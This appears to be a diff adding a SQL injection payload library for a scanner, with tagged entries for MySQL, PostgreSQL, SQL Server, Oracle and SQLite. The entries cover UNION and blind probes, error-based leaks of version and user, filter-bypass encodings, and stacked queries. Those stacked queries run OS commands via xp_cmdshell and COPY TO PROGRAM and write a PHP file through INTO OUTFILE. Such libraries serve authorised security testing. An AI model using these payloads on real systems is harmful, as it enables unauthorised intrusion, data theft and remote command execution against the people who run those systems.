@@ -1,0 +1,1157 @@
+{
+  "schema_version": 2,
+  "category": "sqli",
+  "name": "SQL Injection",
+  "payloads": [
+    {
+      "id": "sqli_union_null_1",
+      "payload": "' UNION SELECT NULL-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "column-discovery"
+      ],
+      "oracle": {
+        "type": "column_count",
+        "columns": 1
+      },
+      "name": "UNION NULL probe (1 column)",
+      "description": "Baseline column probe. Increment NULL count until the error disappears."
+    },
+    {
+      "id": "sqli_union_null_2",
+      "payload": "' UNION SELECT NULL,NULL-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "column-discovery"
+      ],
+      "oracle": {
+        "type": "column_count",
+        "columns": 2
+      },
+      "name": "UNION NULL probe (2 columns)"
+    },
+    {
+      "id": "sqli_union_null_3",
+      "payload": "' UNION SELECT NULL,NULL,NULL-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "column-discovery"
+      ],
+      "oracle": {
+        "type": "column_count",
+        "columns": 3
+      },
+      "name": "UNION NULL probe (3 columns)"
+    },
+    {
+      "id": "sqli_union_null_4",
+      "payload": "' UNION SELECT NULL,NULL,NULL,NULL-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "column-discovery"
+      ],
+      "oracle": {
+        "type": "column_count",
+        "columns": 4
+      },
+      "name": "UNION NULL probe (4 columns)"
+    },
+    {
+      "id": "sqli_union_null_5",
+      "payload": "' UNION SELECT NULL,NULL,NULL,NULL,NULL-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "baseline",
+        "column-discovery"
+      ],
+      "oracle": {
+        "type": "column_count",
+        "columns": 5
+      },
+      "name": "UNION NULL probe (5 columns)"
+    },
+    {
+      "id": "sqli_union_marker_mysql",
+      "payload": "' UNION SELECT 'sentinel_a','sentinel_b'-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "marker",
+        "data-extraction"
+      ],
+      "oracle": {
+        "type": "marker_reflection",
+        "markers": [
+          "sentinel_a",
+          "sentinel_b"
+        ]
+      },
+      "name": "UNION string marker",
+      "description": "Markers appear in the body only when the UNION is executed, not merely reflected."
+    },
+    {
+      "id": "sqli_union_version_mysql",
+      "payload": "' UNION SELECT @@version,2-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "fingerprint"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "\\d+\\.\\d+\\.\\d+"
+      },
+      "name": "MySQL version via UNION"
+    },
+    {
+      "id": "sqli_union_version_pg",
+      "payload": "' UNION SELECT version(),2-- -",
+      "technique": "union_based",
+      "dbms": [
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "fingerprint"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "PostgreSQL \\d+\\."
+      },
+      "name": "PostgreSQL version via UNION"
+    },
+    {
+      "id": "sqli_union_version_mssql",
+      "payload": "' UNION SELECT @@version,2-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mssql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "fingerprint"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Microsoft SQL Server"
+      },
+      "name": "SQL Server version via UNION"
+    },
+    {
+      "id": "sqli_union_version_oracle",
+      "payload": "' UNION SELECT banner,NULL FROM v$version WHERE ROWNUM=1-- -",
+      "technique": "union_based",
+      "dbms": [
+        "oracle"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "fingerprint"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Oracle Database"
+      },
+      "name": "Oracle version via UNION"
+    },
+    {
+      "id": "sqli_bool_true_single",
+      "payload": "' AND '1'='1",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite",
+        "oracle"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-true"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "single_quote_and",
+        "expected": true
+      },
+      "name": "Boolean TRUE (single quote AND)",
+      "pair_payload": "' AND '1'='2"
+    },
+    {
+      "id": "sqli_bool_false_single",
+      "payload": "' AND '1'='2",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite",
+        "oracle"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-false"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "single_quote_and",
+        "expected": false
+      },
+      "name": "Boolean FALSE (single quote AND)",
+      "pair_payload": "' AND '1'='1"
+    },
+    {
+      "id": "sqli_bool_true_numeric",
+      "payload": " AND 1=1",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite",
+        "oracle"
+      ],
+      "contexts": [
+        "numeric"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-true"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "numeric_and",
+        "expected": true
+      },
+      "name": "Boolean TRUE (numeric AND)",
+      "pair_payload": " AND 1=2"
+    },
+    {
+      "id": "sqli_bool_false_numeric",
+      "payload": " AND 1=2",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite",
+        "oracle"
+      ],
+      "contexts": [
+        "numeric"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-false"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "numeric_and",
+        "expected": false
+      },
+      "name": "Boolean FALSE (numeric AND)",
+      "pair_payload": " AND 1=1"
+    },
+    {
+      "id": "sqli_bool_true_double",
+      "payload": "\" AND \"1\"=\"1",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_double_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-true"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "double_quote_and",
+        "expected": true
+      },
+      "name": "Boolean TRUE (double quote AND)",
+      "pair_payload": "\" AND \"1\"=\"2"
+    },
+    {
+      "id": "sqli_bool_false_double",
+      "payload": "\" AND \"1\"=\"2",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_double_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-false"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "double_quote_and",
+        "expected": false
+      },
+      "name": "Boolean FALSE (double quote AND)",
+      "pair_payload": "\" AND \"1\"=\"1"
+    },
+    {
+      "id": "sqli_bool_true_paren",
+      "payload": "') AND ('1'='1",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "parenthesised_string"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-true"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "paren_and",
+        "expected": true
+      },
+      "name": "Boolean TRUE (parenthesis + quote)",
+      "pair_payload": "') AND ('1'='2"
+    },
+    {
+      "id": "sqli_bool_false_paren",
+      "payload": "') AND ('1'='2",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "parenthesised_string"
+      ],
+      "severity": "high",
+      "tags": [
+        "differential-false"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "paren_and",
+        "expected": false
+      },
+      "name": "Boolean FALSE (parenthesis + quote)",
+      "pair_payload": "') AND ('1'='1"
+    },
+    {
+      "id": "sqli_time_mysql_sleep",
+      "payload": "' AND SLEEP(5)-- -",
+      "technique": "time_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 5
+      },
+      "name": "MySQL SLEEP"
+    },
+    {
+      "id": "sqli_time_mysql_benchmark",
+      "payload": "' AND BENCHMARK(10000000,MD5(1))-- -",
+      "technique": "time_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 3
+      },
+      "name": "MySQL BENCHMARK (SLEEP filtered)"
+    },
+    {
+      "id": "sqli_time_mysql_heavy_union",
+      "payload": "' AND (SELECT COUNT(*) FROM information_schema.columns A, information_schema.columns B)>0-- -",
+      "technique": "time_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "no-sleep"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 3
+      },
+      "name": "MySQL heavy query (no SLEEP keyword)"
+    },
+    {
+      "id": "sqli_time_pg_sleep",
+      "payload": "' AND (SELECT 1 FROM pg_sleep(5))-- -",
+      "technique": "time_based",
+      "dbms": [
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 5
+      },
+      "name": "PostgreSQL pg_sleep"
+    },
+    {
+      "id": "sqli_time_pg_generate_series",
+      "payload": "' AND (SELECT COUNT(*) FROM generate_series(1,50000000))>0-- -",
+      "technique": "time_based",
+      "dbms": [
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "no-sleep"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 3
+      },
+      "name": "PostgreSQL generate_series heavy query"
+    },
+    {
+      "id": "sqli_time_mssql_waitfor",
+      "payload": "'; WAITFOR DELAY '0:0:5'-- -",
+      "technique": "time_based",
+      "dbms": [
+        "mssql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 5
+      },
+      "name": "SQL Server WAITFOR DELAY"
+    },
+    {
+      "id": "sqli_time_mssql_heavy",
+      "payload": "'; WITH x AS (SELECT 1 a UNION ALL SELECT a+1 FROM x WHERE a<5000000) SELECT COUNT(*) FROM x-- -",
+      "technique": "time_based",
+      "dbms": [
+        "mssql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "no-sleep"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 3
+      },
+      "name": "SQL Server recursive CTE heavy query"
+    },
+    {
+      "id": "sqli_time_oracle_pipe",
+      "payload": "' AND 1=(SELECT 1 FROM (SELECT DBMS_PIPE.RECEIVE_MESSAGE('a',5) FROM dual))-- -",
+      "technique": "time_based",
+      "dbms": [
+        "oracle"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 5
+      },
+      "name": "Oracle DBMS_PIPE delay"
+    },
+    {
+      "id": "sqli_time_sqlite_heavy",
+      "payload": "' AND 1=(SELECT COUNT(*) FROM (WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<2000000) SELECT x FROM c))-- -",
+      "technique": "time_based",
+      "dbms": [
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "time-delay",
+        "no-sleep"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 3
+      },
+      "name": "SQLite recursive CTE heavy query"
+    },
+    {
+      "id": "sqli_error_mysql_extractvalue",
+      "payload": "' AND EXTRACTVALUE(1,CONCAT(0x5c,(SELECT version())))-- -",
+      "technique": "error_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "XPATH syntax error"
+      },
+      "name": "MySQL EXTRACTVALUE error"
+    },
+    {
+      "id": "sqli_error_mysql_updatexml",
+      "payload": "' AND UPDATEXML(1,CONCAT(0x5c,(SELECT user())),1)-- -",
+      "technique": "error_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "XPATH syntax error"
+      },
+      "name": "MySQL UPDATEXML error"
+    },
+    {
+      "id": "sqli_error_mysql_gtid",
+      "payload": "' AND GTID_SUBSET(CONCAT(0x7e,(SELECT version())),1)-- -",
+      "technique": "error_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak",
+        "waf-bypass"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "GTID_SUBSET|Malformed GTID"
+      },
+      "name": "MySQL GTID_SUBSET error (newer function)"
+    },
+    {
+      "id": "sqli_error_mysql_json_keys",
+      "payload": "' AND JSON_KEYS((SELECT CONCAT('[[',version(),']]')))-- -",
+      "technique": "error_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak",
+        "json"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Invalid JSON text"
+      },
+      "name": "MySQL JSON_KEYS error"
+    },
+    {
+      "id": "sqli_error_mysql_duplicate",
+      "payload": "' AND (SELECT 1 FROM (SELECT COUNT(*),CONCAT(0x7e,(SELECT version()),0x7e,FLOOR(RAND(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+      "technique": "error_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Duplicate entry"
+      },
+      "name": "MySQL duplicate-entry error (classic)"
+    },
+    {
+      "id": "sqli_error_pg_cast",
+      "payload": "' AND 1=CAST((SELECT version()) AS INT)-- -",
+      "technique": "error_based",
+      "dbms": [
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "invalid input syntax for type integer"
+      },
+      "name": "PostgreSQL CAST error"
+    },
+    {
+      "id": "sqli_error_mssql_convert",
+      "payload": "' AND 1=CONVERT(INT,(SELECT @@version))-- -",
+      "technique": "error_based",
+      "dbms": [
+        "mssql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "Conversion failed when converting"
+      },
+      "name": "SQL Server CONVERT error"
+    },
+    {
+      "id": "sqli_error_oracle_ctxsys",
+      "payload": "' AND 1=CTXSYS.DRITHSX.SN(1,(SELECT user FROM dual))-- -",
+      "technique": "error_based",
+      "dbms": [
+        "oracle"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "error-leak"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "ORA-"
+      },
+      "name": "Oracle CTXSYS error"
+    },
+    {
+      "id": "sqli_stacked_insert",
+      "payload": "'; INSERT INTO sentinel_probe VALUES(1)-- -",
+      "technique": "stacked_queries",
+      "dbms": [
+        "mssql",
+        "postgresql",
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "stacked",
+        "side-effect"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "Stacked INSERT (proves multi-statement)",
+      "description": "Only run when the engagement allows write side effects."
+    },
+    {
+      "id": "sqli_stacked_xp_cmdshell",
+      "payload": "'; EXEC xp_cmdshell 'whoami'-- -",
+      "technique": "stacked_queries",
+      "dbms": [
+        "mssql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "stacked",
+        "rce"
+      ],
+      "oracle": {
+        "type": "regex",
+        "pattern": "[a-z0-9_-]+\\\\[a-z0-9_-]+|nt authority"
+      },
+      "name": "SQL Server xp_cmdshell RCE probe"
+    },
+    {
+      "id": "sqli_stacked_pg_copy",
+      "payload": "'; COPY (SELECT '') TO PROGRAM 'id'-- -",
+      "technique": "stacked_queries",
+      "dbms": [
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "stacked",
+        "rce"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "PostgreSQL COPY TO PROGRAM (superuser)"
+    },
+    {
+      "id": "sqli_stacked_mysql_outfile",
+      "payload": "' UNION SELECT '<?php phpinfo(); ?>' INTO OUTFILE '/tmp/sentinel.php'-- -",
+      "technique": "stacked_queries",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "critical",
+      "tags": [
+        "file-write"
+      ],
+      "oracle": {
+        "type": "manual"
+      },
+      "name": "MySQL INTO OUTFILE (FILE privilege)"
+    },
+    {
+      "id": "sqli_order_by_columns",
+      "payload": "' ORDER BY 5-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite",
+        "oracle"
+      ],
+      "contexts": [
+        "string_single_quote",
+        "numeric"
+      ],
+      "severity": "medium",
+      "tags": [
+        "column-discovery"
+      ],
+      "oracle": {
+        "type": "column_count_via_order_by",
+        "columns": 5
+      },
+      "name": "ORDER BY column count probe",
+      "description": "Error at ORDER BY N and success at N-1 reveals the column count."
+    },
+    {
+      "id": "sqli_waf_comment_or",
+      "payload": "'/**/OR/**/1=1-- -",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "differential-true"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "comment_or",
+        "expected": true
+      },
+      "name": "WAF bypass: /**/OR/**/",
+      "bypass_techniques": [
+        "comment_insertion"
+      ],
+      "pair_payload": "'/**/AND/**/1=1-- -"
+    },
+    {
+      "id": "sqli_waf_version_comment",
+      "payload": "'/*!50000OR*/1=1-- -",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "mysql-versioned-comment"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "versioned_comment",
+        "expected": true
+      },
+      "name": "WAF bypass: MySQL versioned comment",
+      "bypass_techniques": [
+        "versioned_comment"
+      ],
+      "pair_payload": "'/*!50000AND*/1=1-- -"
+    },
+    {
+      "id": "sqli_waf_newline",
+      "payload": "'%0aOR%0a1=1-- -",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "whitespace"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "newline_or",
+        "expected": true
+      },
+      "name": "WAF bypass: newline as whitespace",
+      "bypass_techniques": [
+        "whitespace_substitution"
+      ],
+      "pair_payload": "'%0aAND%0a1=1-- -"
+    },
+    {
+      "id": "sqli_waf_fullwidth",
+      "payload": "' ＯＲ 1=1-- -",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass",
+        "unicode"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "fullwidth_or",
+        "expected": true
+      },
+      "name": "WAF bypass: full-width Unicode keywords",
+      "bypass_techniques": [
+        "unicode_normalisation"
+      ],
+      "pair_payload": "' ＡＮＤ 1=1-- -"
+    },
+    {
+      "id": "sqli_waf_hex_string",
+      "payload": "' OR 0x31=0x31-- -",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "mssql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "hex"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "hex_or",
+        "expected": true
+      },
+      "name": "WAF bypass: hex literals",
+      "bypass_techniques": [
+        "hex_encoding"
+      ],
+      "pair_payload": "' AND 0x31=0x31-- -"
+    },
+    {
+      "id": "sqli_waf_concat_like",
+      "payload": "' OR 1 LIKE 1-- -",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "medium",
+      "tags": [
+        "waf-bypass",
+        "operator-substitution"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "like_or",
+        "expected": true
+      },
+      "name": "WAF bypass: LIKE instead of =",
+      "bypass_techniques": [
+        "operator_substitution"
+      ],
+      "pair_payload": "' AND 1 LIKE 1-- -"
+    },
+    {
+      "id": "sqli_waf_chunked_union",
+      "payload": "'%0d%0aUNION%0d%0aSELECT%0d%0aNULL-- -",
+      "technique": "union_based",
+      "dbms": [
+        "mysql",
+        "postgresql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "high",
+      "tags": [
+        "waf-bypass",
+        "crlf-whitespace"
+      ],
+      "oracle": {
+        "type": "column_count",
+        "columns": 1
+      },
+      "name": "WAF bypass: CRLF whitespace around UNION",
+      "bypass_techniques": [
+        "whitespace_substitution"
+      ]
+    },
+    {
+      "id": "sqli_second_order_hint",
+      "payload": "sentinel'||(SELECT 'x')||'",
+      "technique": "second_order",
+      "dbms": [
+        "postgresql",
+        "sqlite"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "medium",
+      "tags": [
+        "second-order",
+        "manual"
+      ],
+      "oracle": {
+        "type": "marker_reflection",
+        "markers": [
+          "sentinel'x'"
+        ]
+      },
+      "name": "Second-order probe (stored then re-used)"
+    },
+    {
+      "id": "sqli_numeric_tautology",
+      "payload": "0 OR 1=1",
+      "technique": "boolean_based",
+      "dbms": [
+        "mysql",
+        "postgresql",
+        "mssql",
+        "sqlite",
+        "oracle"
+      ],
+      "contexts": [
+        "numeric"
+      ],
+      "severity": "high",
+      "tags": [
+        "tautology"
+      ],
+      "oracle": {
+        "type": "boolean_pair",
+        "pair": "numeric_or",
+        "expected": true
+      },
+      "name": "Numeric tautology",
+      "pair_payload": "0 AND 1=1"
+    },
+    {
+      "id": "sqli_legacy_polyglot",
+      "payload": "SLEEP(1) /*' or SLEEP(1) or '\" or SLEEP(1) or \"*/",
+      "technique": "time_based",
+      "dbms": [
+        "mysql"
+      ],
+      "contexts": [
+        "string_single_quote"
+      ],
+      "severity": "medium",
+      "tags": [
+        "polyglot",
+        "legacy"
+      ],
+      "oracle": {
+        "type": "time_delay",
+        "seconds": 1
+      },
+      "name": "Legacy universal SQLi polyglot",
+      "usage_guide": "Detection only: a delay means the comment/quote juggling parsed."
+    }
+  ]
+}
